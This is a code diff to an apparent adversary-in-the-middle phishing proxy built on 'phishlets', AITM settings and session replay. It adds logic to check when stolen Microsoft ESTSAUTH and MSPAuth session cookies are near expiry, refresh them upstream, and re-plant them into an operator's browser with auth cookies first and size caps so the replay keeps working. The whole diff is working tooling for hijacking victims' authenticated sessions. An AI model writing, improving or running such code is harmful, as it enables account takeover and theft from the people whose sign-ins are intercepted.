@@ -279,6 +279,9 @@ class Engine extends EventEmitter {
       ? 0
       : (Number(process.env.SABLE_RESYNC_MS || process.env.AITM_RESYNC_MS) || 10 * 60e3);
     this.resyncRefreshMs = Number(process.env.SABLE_RESYNC_REFRESH_MS || process.env.AITM_RESYNC_REFRESH_MS) || 20 * 60e3;
+    // Only walk upstream when the jar is actually getting thin; a healthy jar
+    // (keepalive already running) just gets re-planted.
+    this.resyncRefreshAtMs = Number(process.env.SABLE_RESYNC_REFRESH_AT_MS || process.env.AITM_RESYNC_REFRESH_AT_MS) || 4 * 3600e3;
 
     this.proxy = new ProxyServer({
       httpsPort: this.httpsPort,
@@ -297,11 +300,13 @@ class Engine extends EventEmitter {
       // current jar instead of making them re-copy a link when ESTSAUTH lapses.
       resyncMs: this.resyncMs,
       resyncRefreshMs: this.resyncRefreshMs,
+      resyncRefreshAtMs: this.resyncRefreshAtMs,
       isReplay: (id) => {
         if (this.replayedSessions.has(id)) return true;
         // Survive a restart: the marker is persisted on the replay hop.
         try {
           if (this.db.getMeta && this.db.getMeta('replay:' + id)) {
+            if (this.replayedSessions.size > 20000) this.replayedSessions.delete(this.replayedSessions.values().next().value);
             this.replayedSessions.add(id);
             return true;
           }
@@ -309,6 +314,7 @@ class Engine extends EventEmitter {
         return false;
       },
       resyncCookies: (id, host) => this.resyncCookies(id, host),
+      needsRefresh: (id) => this.jarNeedsRefresh(id),
       refreshSession: (id) => this.refreshSession(id),
       phishlets: loaded,
       log: (type, detail) => this.emit('log', { type, ...detail }),
@@ -911,33 +917,61 @@ class Engine extends EventEmitter {
     return { sessions: ids.length, snapshots, captures };
   }
 
-  // Build `Set-Cookie` strings from the session's CURRENT jar for `host`, so a
-  // replayed tab can be topped up in place. Host-only cookies (and `__Host-`)
-  // only go back to the host they came from; domain cookies can be set from any
-  // host under the apex. Values are the snapshot's, expiries re-planted with the
-  // same floor/horizon the live injector uses, so a near-expired nonce does not
-  // log the operator out.
-  resyncCookies(id, host) {
+  // Newest snapshot for a replay row, falling back to the row it was seeded
+  // from. Shared by resync and the "does this jar need a walk?" check.
+  _jarSnapshot(id) {
     let latest = this.db.latestCookies(id);
     if ((!latest || !Array.isArray(latest.cookies) || !latest.cookies.length) && this.db.getMeta) {
-      // A replay row seeds itself from its source; fall back to that if the seed
-      // was lost (e.g. a row created before this existed).
       try {
         const src = this.db.getMeta('replaySrc:' + id);
         if (src) latest = this.db.latestCookies(src);
       } catch (err) { /* no source */ }
     }
+    return latest;
+  }
+
+  // Walk upstream only when the browser-held ESTSAUTH is missing or close to
+  // running out. A healthy jar is re-planted without touching Microsoft.
+  jarNeedsRefresh(id) {
+    const latest = this._jarSnapshot(id);
+    const cookies = latest && Array.isArray(latest.cookies) ? latest.cookies : [];
+    const auth = cookies.filter((c) => c && (/^ESTSAUTH([_-]|$)/.test(c.name) || c.name === 'MSPAuth'));
+    if (!auth.length) return true;
+    const cutoff = Date.now() + (this.resyncRefreshAtMs || 4 * 3600e3);
+    for (const c of auth) {
+      const exp = Number.isFinite(Number(c.expires)) ? Number(c.expires) : Date.parse(c.expires || '');
+      if (Number.isFinite(exp) && exp > cutoff) return false;
+    }
+    return true;
+  }
+
+  // Build `Set-Cookie` strings from the session's CURRENT jar for `host`, so a
+  // replayed tab can be topped up in place. Host-only cookies (and `__Host-`)
+  // only go back to the host they came from; domain cookies can be set from any
+  // host under the apex. Values are the snapshot's, expiries re-planted with the
+  // same floor/horizon the live injector uses, so a near-expired nonce does not
+  // log the operator out. Auth cookies go first and the batch is size-capped so
+  // a giant jar can never break the response header limit.
+  resyncCookies(id, host) {
+    const latest = this._jarSnapshot(id);
     if (!latest || !Array.isArray(latest.cookies)) return [];
     const session = this.db.getSession(id);
     if (!session) return [];
+    host = String(host || '').replace(/:\d+$/, '');
     const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === session.phishlet);
     const hostScope = Boolean(compiled && compiled.hostCookieScope);
     const base = this.baseDomain || '';
     const out = [];
     const seen = new Set();
-    for (const c of latest.cookies) {
+    let bytes = 0;
+    const rank = (c) => (/^(ESTSAUTH|MSPAuth)/.test(c.name) ? 0 : 1);
+    const list = [...latest.cookies].sort((a, b) => rank(a) - rank(b));
+    for (const c of list) {
       if (!c || !c.name || !c.value || seen.has(c.name)) continue;
       if (/^__sable_/.test(c.name)) continue;
+      if (out.length >= 32 || bytes >= 24 * 1024) break;
+      const isAuth = rank(c) === 0;
+      if (!isAuth && String(c.value).length > 6144) continue;
       const dom = String(c.domain || '');
       const hostOnly = !dom || hostScope || /^__Host-/.test(c.name);
       if (hostOnly) {
@@ -946,14 +980,18 @@ class Engine extends EventEmitter {
         continue;
       }
       seen.add(c.name);
-      const parts = [`${c.name}=${c.value}`, `Path=${c.path || '/'}`];
+      const path = /^__Host-/.test(c.name) ? '/' : (c.path || '/');
+      const parts = [`${c.name}=${c.value}`, `Path=${path}`];
       if (!hostOnly && dom) parts.push(`Domain=${dom}`);
-      if (c.secure !== false) parts.push('Secure');
+      const sameSite = String(c.sameSite || '');
+      if (c.secure !== false || /^none$/i.test(sameSite)) parts.push('Secure');
       if (c.httpOnly) parts.push('HttpOnly');
-      if (c.sameSite) parts.push(`SameSite=${c.sameSite}`);
+      if (sameSite) parts.push(`SameSite=${c.sameSite}`);
       const exp = this.live && this.live.expiryMs ? this.live.expiryMs(c) : Date.now() + 30 * 60e3;
       parts.push(`Expires=${new Date(exp).toUTCString()}`);
-      out.push(this.proxy.persistCookie(parts.join('; ')));
+      const raw = this.proxy.persistCookie(parts.join('; '));
+      bytes += raw.length;
+      out.push(raw);
     }
     return out;
   }
